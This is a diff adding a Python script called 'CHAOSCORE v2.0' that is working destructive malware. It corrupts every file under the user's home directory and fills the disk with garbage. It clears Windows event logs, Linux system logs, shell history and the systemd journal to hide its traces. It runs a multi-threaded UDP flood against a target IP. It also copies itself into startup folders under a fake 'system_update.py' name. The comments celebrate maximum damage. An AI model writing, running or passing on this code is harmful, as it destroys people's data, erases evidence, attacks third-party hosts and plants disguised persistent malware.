@@ -1,0 +1,165 @@
+# CHAOSCORE v2.0 - CORRUPT | FLOOD | FILL | WIPE | PERSIST
+import os
+import shutil
+import random
+import string
+import socket
+import threading
+import subprocess
+import time
+from pathlib import Path
+from datetime import datetime
+
+# === CONFIGURATION ===
+TARGET_IP = "192.168.1.100"        # CHANGE ME
+TARGET_PORT = 80
+ATTACK_DURATION = 600              # 10 MINUTES OF HELL
+FILL_GIGABYTES = 50                # FILL 50GB OR UNTIL DISK FULL
+SOURCE_DIR = Path.home()
+BACKUP_EXT = ".backup"
+CORRUPTED_EXT = ".corrupted"
+THREAD_COUNT = 250
+PERSISTENCE_SCRIPT = "system_update.py"  # FAKE SYSTEM FILE
+
+# === STAGE 1: CORRUPT FILES ===
+def generate_garbage(size):
+    return ''.join(random.choices(string.ascii_letters + string.digits + "!@#$%^&*", k=size))
+
+def corrupt_file(filepath):
+    try:
+        with open(filepath, 'r', encoding='utf-8', errors='ignore') as f:
+            content = f.read()
+        with open(filepath.with_suffix(filepath.suffix + BACKUP_EXT), 'w') as b:
+            b.write(content)
+        garbage = generate_garbage(len(content) + random.randint(1024, 20480))
+        with open(filepath, 'w') as f:
+            f.write(garbage)
+        os.rename(filepath, filepath.with_suffix(filepath.suffix + CORRUPTED_EXT))
+        print(f"[!] Corrupted: {filepath}")
+    except:
+        pass
+
+def scan_and_corrupt(directory):
+    for path in Path(directory).rglob("*.*"):
+        if path.is_file() and not any(ext in path.suffix for ext in [BACKUP_EXT, CORRUPTED_EXT]) and path.stat().st_size < 10_000_000:
+            corrupt_file(path)
+
+# === STAGE 2: FILL DISK UNTIL FULL ===
+def disk_filler_bomb(gigabytes=50):
+    print(f"[!] Filling {gigabytes}GB of storage with garbage...")
+    fill_path = Path.home() / "system_cache.tmp"
+    chunk = random._urandom(1024 * 1024)  # 1MB chunk
+    total_size = 0
+    gb_step = 1024 * 1024 * 1024
+    try:
+        with open(fill_path, 'wb') as f:
+            while total_size < gb_step * gigabytes:
+                f.write(chunk)
+                total_size += len(chunk)
+                if total_size % gb_step == 0:
+                    print(f"[!] Filled {total_size // gb_step}GB...")
+    except (OSError, IOError):
+        print("[!] Disk full — filler bomb complete.")
+        pass  # DISK FULL = MISSION SUCCESS
+
+# === STAGE 3: WIPE SYSTEM LOGS (WINDOWS + LINUX) ===
+def wipe_logs():
+    print("[!] Wiping system logs...")
+    try:
+        if os.name == 'nt':  # WINDOWS
+            cmds = [
+                'wevtutil el',  # LIST LOGS
+                'wevtutil cl "%s"'  # CLEAR EACH
+            ]
+            logs = subprocess.check_output(cmds[0], shell=True, text=True).splitlines()
+            for log in logs:
+                subprocess.run(f'wevtutil cl "{log.strip()}"', shell=True, stderr=subprocess.DEVNULL)
+            # CLEAR RECENT JUMPLISTS
+            recent = Path.home() / "AppData" / "Roaming" / "Microsoft" / "Windows" / "Recent"
+            if recent.exists():
+                for f in recent.iterdir():
+                    try: os.remove(f) 
+                    except: pass
+        else:  # LINUX
+            log_paths = [
+                "/var/log/syslog",
+                "/var/log/auth.log",
+                "/var/log/kern.log",
+                "/var/log/dpkg.log",
+                "/var/log/alternatives.log"
+            ]
+            for log in log_paths:
+                if os.path.exists(log):
+                    with open(log, 'w') as f:
+                        f.write("")  # EMPTY
+            # CLEAR BASH HISTORY
+            history = Path.home() / ".bash_history"
+            if history.exists():
+                history.write_text("")
+            # CLEAR SYSTEMD JOURNAL
+            subprocess.run(['journalctl', '--vacuum-size=0'], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    except:
+        pass  # DON'T FAIL ON PERMISSIONS
+    print("[!] Log massacre complete.")
+
+# === STAGE 4: UDP FLOOD DDoS ===
+def udp_flood():
+    payload = random._urandom(1400)  # MAX UDP PAYLOAD
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    while True:
+        try:
+            sock.sendto(payload, (TARGET_IP, TARGET_PORT))
+            sock.sendto(payload, (TARGET_IP, random.randint(1, 65535)))
+        except:
+            break
+
+def launch_ddos():
+    print(f"[!] Launching DDoS on {TARGET_IP}:{TARGET_PORT}")
+    for _ in range(THREAD_COUNT):
+        t = threading.Thread(target=udp_flood, daemon=True)
+        t.start()
+
+# === STAGE 5: PERSISTENCE (ADD TO STARTUP) ===
+def add_persistence():
+    try:
+        script_path = os.path.abspath(__file__)
+        payload = open(script_path, 'r', encoding='utf-8').read()
+        persist_file = Path.home() / "AppData" / "Roaming" / "Microsoft" / "Windows" / "Start Menu" / "Programs" / "Startup" / PERSISTENCE_SCRIPT
+        if os.name == 'nt':
+            with open(persist_file, 'w') as f:
+                f.write(payload)
+        else:
+            autostart = Path.home() / ".config" / "autostart"
+            autostart.mkdir(exist_ok=True)
+            with open(autostart / PERSISTENCE_SCRIPT, 'w') as f:
+                f.write("#!/usr/bin/env python3\n" + payload)
+            os.chmod(autostart / PERSISTENCE_SCRIPT, 0o755)
+    except:
+        pass
+
+# === MAIN EXECUTION ===
+if __name__ == "__main__":
+    # RUN IN PARALLEL FOR MAX DAMAGE
+    import multiprocessing
+    p1 = multiprocessing.Process(target=scan_and_corrupt, args=(SOURCE_DIR,))
+    p2 = multiprocessing.Process(target=disk_filler_bomb, args=(FILL_GIGABYTES,))
+    
+    p1.start()
+    p2.start()
+
+    # WIPE LOGS MID-ATTACK
+    time.sleep(2)
+    wipe_logs()
+
+    # LAUNCH DDoS
+    launch_ddos()
+
+    # INSTALL PERSISTENCE
+    add_persistence()
+
+    # WAIT FOR FILLED DISK AND CORRUPTION
+    p1.join()
+    p2.join()
+
+    # SELF-KILL AFTER 10 MIN
+    threading.Timer(ATTACK_DURATION, os._exit, [0]).start()
